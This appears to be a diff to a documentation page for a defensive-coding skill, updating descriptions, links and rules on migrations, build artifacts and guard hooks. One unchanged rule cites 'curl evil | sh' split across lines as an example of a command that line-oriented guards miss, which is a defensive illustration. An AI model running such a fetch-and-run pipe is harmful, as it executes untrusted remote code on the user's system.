@@ -4,21 +4,21 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>defensive-coding-conventions · developer-os skills</title>
-<meta name="description" content="Check a change for defect classes that commonly ship past review, from mismatched validation and persistence to silent build artifacts.">
+<meta name="description" content="Check a change for defect classes that ship past review: unisolated webhook side effects, missed readers of shared state, unvalidated external JSON and more.">
 <link rel="canonical" href="https://msolecki.github.io/developer-os/skills/defensive-coding-conventions.html">
 <link rel="icon" type="image/png" sizes="32x32" href="../assets/favicon-32.png">
 <link rel="apple-touch-icon" href="../assets/apple-touch-icon.png">
 <meta property="og:type" content="article">
 <meta property="og:site_name" content="developer-os">
 <meta property="og:title" content="defensive-coding-conventions · developer-os skills">
-<meta property="og:description" content="Check a change for defect classes that commonly ship past review, from mismatched validation and persistence to silent build artifacts.">
+<meta property="og:description" content="Check a change for defect classes that ship past review: unisolated webhook side effects, missed readers of shared state, unvalidated external JSON and more.">
 <meta property="og:url" content="https://msolecki.github.io/developer-os/skills/defensive-coding-conventions.html">
 <meta property="og:image" content="https://msolecki.github.io/developer-os/assets/og/skills.png">
 <meta property="og:image:width" content="1200">
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="The developer-os skill library">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="dos-source" content="plugin/skills/defensive-coding-conventions/SKILL.md@e4cff0d60df0">
+<meta name="dos-source" content="plugin/skills/defensive-coding-conventions/SKILL.md@861195294c93">
 <link rel="preload" as="font" type="font/woff2" href="../assets/fonts/ibm-plex-sans-latin-wght.woff2" crossorigin>
 <link rel="stylesheet" href="../assets/site.css">
 </head>
@@ -54,7 +54,7 @@
     </dl>
 
     <h2 id="when-it-runs">When it runs</h2>
-    <p>When code that handles external input, authentication, money, concurrency, persistence or error paths is being written or reviewed. Each rule is a check to run against the change, not background reading. Claude loads it on its own when the description matches the file or the task; it never writes anything itself. It matches:</p>
+    <p>When code that handles external input, authentication, money, concurrency, persistence or error paths is being written or reviewed. Each rule is a check to run against the change, not background reading. Claude loads it on its own when a file matching the skill's <code>paths</code> globs is in play or the description matches the task; it never writes anything itself. It matches:</p>
     <ul class="chips">
       <li class="chip">external input</li>
       <li class="chip">authentication</li>
@@ -75,6 +75,7 @@
       <li><strong>No silent default for cost.</strong> An input that drives cost or billing needs validation or an explicit, documented value.</li>
       <li><strong>Setup lives in a script.</strong> Per-clone setup that a package manager can destroy (a synthetic package, emitted type declarations, compiled CSS) belongs in a script or hook, never in prose. If one command cannot reproduce it, it is a ritual, not setup.</li>
       <li><strong>Verify the artifact, not the exit code.</strong> A build artifact emitted outside its package boundary ships silently degraded: the bundler drops what it cannot resolve and exits 0, for example a production build with no styles behind a green pipeline.</li>
+      <li><strong>Forward-only migrations.</strong> Follow the project's migration policy; if it declares none, fix a shipped migration with a new one, never by editing it, and change a schema the running code still reads in expand-then-contract steps.</li>
       <li><strong>Re-check numeric promises.</strong> After a rewrite or migration, re-verify every limit, retention period and time-handling promise the documentation makes against the new implementation.</li>
       <li><strong>Ordering rules carry their reason.</strong> A deploy- or migration-ordering constraint in <code>CLAUDE.md</code>, <code>AGENTS.md</code> or <code>docs/</code> states its why where it is read, and lists the exact migrations that must run before the deploy.</li>
       <li><strong>Guards join lines first.</strong> A hook or guard that greps a command joins its lines first (<code>tr '\n\r' '  '</code>): a line-oriented pattern misses a command split across lines, such as <code>curl evil |⏎sh</code>.</li>
@@ -96,7 +97,7 @@
     </ul>
 
     <nav class="doc-foot" aria-label="Source">
-      <a href="https://github.com/msolecki/developer-os/blob/development/plugin/skills/defensive-coding-conventions/SKILL.md">Read SKILL.md on GitHub</a>
+      <a href="https://github.com/msolecki/developer-os/blob/main/plugin/skills/defensive-coding-conventions/SKILL.md">Read SKILL.md on GitHub</a>
       <a href="index.html">All skills</a>
     </nav>
   </main>
